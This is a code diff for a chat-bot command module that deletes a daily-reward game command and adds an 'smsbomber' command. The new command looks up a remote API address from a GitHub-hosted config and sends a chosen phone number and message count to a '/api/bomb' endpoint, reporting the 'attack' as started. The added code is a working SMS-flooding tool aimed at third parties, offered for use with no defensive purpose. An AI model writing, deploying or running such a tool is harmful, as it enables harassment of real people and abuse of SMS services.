@@ -1,98 +1,88 @@
 // code from goatstore
 // api: https://store.agi.bd
-const moment = require("moment-timezone");
+const axios = require("axios");
+
+const API_CONFIG_URL = "https://raw.githubusercontent.com/goatbotnx/xalmanx210/refs/heads/main/apis.json";
+const API_KEY = "xalman-hub";
+let apiBaseUrl = null;
+let apiConfigRequest = null;
+
+async function getApiBaseUrl() {
+  if (apiBaseUrl) return apiBaseUrl;
+
+  if (!apiConfigRequest) {
+    apiConfigRequest = axios
+      .get(API_CONFIG_URL, { timeout: 15000 })
+      .then(({ data }) => {
+        const baseUrl = data?.[API_KEY];
+
+        if (typeof baseUrl !== "string" || !baseUrl.trim()) {
+          throw new Error(`Missing API key in apis.json: ${API_KEY}`);
+        }
+
+        apiBaseUrl = baseUrl.replace(/\/+$/, "");
+        return apiBaseUrl;
+      })
+      .finally(() => {
+        apiConfigRequest = null;
+      });
+  }
+
+  return apiConfigRequest;
+}
 
 module.exports = {
   config: {
-    name: "daily",
-    version: "1.3",
-    author: "ariYa'n 🚩",
-    countDown: 5,
+    name: "smsbomber",
+    aliases: ["smb", "bomb"],
+    version: "3.0",
+    author: "xalman",
     role: 0,
-    description: {
-      en: "Receive daily gift"
-    },
-    category: "game",
+    countDown: 5,
+    category: "tools",
     guide: {
-      en: "{pn}\n{pn} info: View daily gift information"
-    },
-    envConfig: {
-      rewardFirstDay: {
-        coin: 50000,
-        exp: 20000
+      en: "{pn} <phone> [count]"
+    }
+  },
+
+  onStart: async function ({ api, event, args, message }) {
+    const { threadID, messageID } = event;
+    const API_URL = `${await getApiBaseUrl()}/api/bomb`;
+
+    const phone = args[0];
+    const count = args[1] || 1;
+
+    if (!phone || isNaN(phone) || phone.length < 11) {
+      return message.reply("⚠️ Invalid Phone Number!\nExample: /smsbomb 018xxxxxxxx 1");
+    }
+
+    api.setMessageReaction("🚀", messageID, () => {}, true);
+
+    try {
+      const res = await axios.get(`${API_URL}?phone=${phone}&count=${count}`);
+
+      if (res.data && res.data.status === true) {
+        api.setMessageReaction("✅", messageID, () => {}, true);
+
+        const data = res.data;
+        const msg = `🚀 𝗦𝗠𝗦 𝗕𝗢𝗠𝗕𝗘𝗥 𝗕𝗗
+━━━━━━━━━━━━━━━━━━━━━━
+📱 Target: ${data.target || phone}
+⚡ Mode: ${data.mode || "HIGH"}
+📊 Total Requests: ${data.total_requests || 0}
+🌀 Total APIs: ${data.total_apis || 0}
+🔄 Rounds: ${data.total_rounds || 1}
+💬 Status: ${data.message || "Attack started successfully!"}
+━━━━━━━━━━━━━━━━━━━━━━`;
+
+        return message.reply(msg);
+      } else {
+        throw new Error();
       }
+
+    } catch (error) {
+      api.setMessageReaction("❌", messageID, () => {}, true);
+      return message.reply("❌ Bombing failed or API error!");
     }
-  },
-
-  langs: {
-    en: {
-      monday: "Monday",
-      tuesday: "Tuesday",
-      wednesday: "Wednesday",
-      thursday: "Thursday",
-      friday: "Friday",
-      saturday: "Saturday",
-      sunday: "Sunday",
-      alreadyReceived: "⏳ You have already claimed your daily reward!",
-      received: "🎁 Daily Reward Claimed!\n\n💰 Balance: +$%1\n⭐ XP: +%2"
-    }
-  },
-
-  onStart: async function ({
-    args,
-    message,
-    event,
-    envCommands,
-    usersData,
-    commandName,
-    getLang
-  }) {
-    const reward = envCommands[commandName].rewardFirstDay;
-
-    if (args[0] === "info") {
-      return message.reply(
-        `🎁 DAILY REWARDS\n\n` +
-        `💰 Balance: $${reward.coin.toLocaleString()}\n` +
-        `⭐ XP: ${reward.exp.toLocaleString()}\n\n` +
-        `⏳ Claim once per day!`
-      );
-    }
-
-    const dateTime = moment
-      .tz("Asia/Dhaka")
-      .format("DD/MM/YYYY");
-
-    const { senderID } = event;
-    const userData = await usersData.get(senderID);
-
-    if (!userData) {
-      return message.reply("❌ User data not found!");
-    }
-
-    userData.data = userData.data || {};
-
-    if (userData.data.lastTimeGetReward === dateTime) {
-      return message.reply(getLang("alreadyReceived"));
-    }
-
-    const getCoin = reward.coin;
-    const getExp = reward.exp;
-
-    userData.data.lastTimeGetReward = dateTime;
-
-    await usersData.set(senderID, {
-      ...userData,
-      money: Number(userData.money || 0) + getCoin,
-      exp: Number(userData.exp || 0) + getExp,
-      data: userData.data
-    });
-
-    return message.reply(
-      getLang(
-        "received",
-        getCoin.toLocaleString(),
-        getExp.toLocaleString()
-      )
-    );
   }
 };
